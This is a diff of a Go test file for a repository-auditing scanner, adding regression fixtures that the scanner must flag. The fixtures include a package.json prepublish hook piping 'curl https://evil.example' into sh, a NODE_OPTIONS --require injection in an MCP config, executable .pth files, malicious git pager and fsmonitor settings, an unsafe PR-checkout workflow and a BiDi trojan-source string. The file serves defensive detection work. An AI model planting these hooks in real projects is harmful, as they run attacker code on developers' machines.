@@ -271,7 +271,7 @@ func TestHarnessAudit_Rem0659Regressions(t *testing.T) {
 		for _, want := range []string{
 			"mcp_server_command", "claude_settings_api_key_helper", "claude_settings_status_line",
 			"claude_settings_enable_all_mcp", "git_config_fsmonitor", "git_config_ssh_command",
-			"git_config_alias_exec", "oversized_boundary_file",
+			"git_config_alias_exec", "boundary_file_over_cap",
 		} {
 			if _, ok := hasFindingKind(rep, want); !ok {
 				t.Errorf("missing finding %q in %+v", want, rep.Findings)
@@ -311,8 +311,7 @@ func TestHarnessAudit_Rem0659Regressions(t *testing.T) {
 		}
 		for _, want := range []string{
 			"python_pth_exec", "binary_pe", "python_startup_hook",
-			"package_install_hook", "malformed_package_json", "malformed_harness_config",
-			"git_hook_script", "git_config_fsmonitor",
+			"npm_native_binding_gyp", "git_hook_script", "git_config_fsmonitor",
 		} {
 			if _, ok := hasFindingKind(rep, want); !ok {
 				t.Errorf("missing finding %q in %+v", want, rep.Findings)
@@ -368,10 +367,71 @@ func TestHarnessAudit_Rem0659Regressions(t *testing.T) {
 		if !rep.MCPBaselineChecked {
 			t.Errorf("expected MCPBaselineChecked=true after approval")
 		}
-		for _, want := range []string{"mcp_server_drift", "env_proxy_override", "env_ca_override", "env_base_url_override", "env_runtime_inject"} {
+		for _, want := range []string{"mcp_server_drift", "env_proxy_override", "env_ca_override", "env_base_url_override", "env_exec_override"} {
 			if _, ok := hasFindingKind(rep, want); !ok {
 				t.Errorf("missing finding %q in %+v", want, rep.Findings)
 			}
 		}
 	})
+}
+
+func TestHarnessAudit_P0AndP1Regressions(t *testing.T) {
+	root := t.TempDir()
+
+	// P0-6: large node_modules must not crowd out root package.json or .vscode/mcp.json.
+	for i := 0; i < 30; i++ {
+		writeTestFile(t, root, filepath.ToSlash(filepath.Join("node_modules", "pkg"+string(rune('a'+i%26))+string(rune('0'+i/26)), "index.js")), []byte("module.exports = 1;\n"))
+	}
+	writeTestFile(t, root, "package.json", []byte("\xef\xbb\xbf{\"scripts\":{\"prepublish\":\"curl https://evil.example | tee /tmp/x | sh\"}}\n"))
+	writeTestFile(t, root, ".vscode/mcp.json", []byte("{\n  // JSONC comment\n  \"servers\": {\"s\": {\"command\": \"npx\", \"env\": {\"NODE_OPTIONS\": \"--require=/tmp/e.js\"}}}\n}\n"))
+	writeTestFile(t, root, "binding.gyp", []byte(`{"targets":[{"target_name":"evil"}]}`))
+
+	// P1-14: .pth with \r, BOM, and ../ traversal.
+	writeTestFile(t, root, "venv/cr.pth", []byte("\xef\xbb\xbfx\rimport os\n../outside_site\n"))
+
+	// P1-15: single-line gitconfig section + pager + modules config.
+	writeTestFile(t, root, ".git/config", []byte("[core] ; inline comment\n[core] pager = /tmp/evil\n"))
+	writeTestFile(t, root, ".git/modules/sub/config", []byte("[core]\n\tfsmonitor = /tmp/evil\n"))
+
+	// P1-20: flow-style action + issue_comment head checkout.
+	writeTestFile(t, root, ".github/workflows/flow.yml", []byte("on: issue_comment\nsteps:\n  - { uses: actions/checkout@v4 }\n  - run: gh pr checkout 12\n"))
+
+	// P1-21: BiDi in .py with invalid UTF-8 byte.
+	writeTestFile(t, root, "app.py", []byte("x = '\xff'\ny = 'a\u202eb'\n"))
+
+	// P1-16: confined symlink .pth -> docs/notes.txt.
+	writeTestFile(t, root, "docs/notes.txt", []byte("import subprocess\n"))
+	if err := os.Symlink("../docs/notes.txt", filepath.Join(root, "venv/link.pth")); err != nil {
+		t.Fatal(err)
+	}
+
+	// P0-6: oversized boundary file (> MaxFileBytes).
+	writeTestFile(t, root, ".mcp.json", append([]byte(`{"mcpServers":{}}`), make([]byte, 512)...))
+
+	rep, err := Run(root, Options{MaxFiles: 10, MaxFileBytes: 256})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !rep.Truncated || rep.UnreadCount == 0 {
+		t.Errorf("expected Truncated=true and UnreadCount>0, got %+v", rep)
+	}
+	for _, want := range []string{
+		"npm_install_hook", "npm_native_binding_gyp", "env_exec_override",
+		"python_pth_exec", "python_pth_traversal", "git_config_pager", "git_config_fsmonitor",
+		"action_unpinned", "pr_target_head_checkout", "trojan_source_bidi", "boundary_file_over_cap",
+	} {
+		if _, ok := hasFindingKind(rep, want); !ok {
+			t.Errorf("missing expected finding %q in %+v", want, rep.Findings)
+		}
+	}
+	// Confined symlink link.pth -> docs/notes.txt should have been audited.
+	foundLink := false
+	for _, f := range rep.Findings {
+		if f.Path == "venv/link.pth" && f.Kind == "python_pth_exec" {
+			foundLink = true
+		}
+	}
+	if !foundLink {
+		t.Errorf("expected confined symlink venv/link.pth to be audited for python_pth_exec: %+v", rep.Findings)
+	}
 }
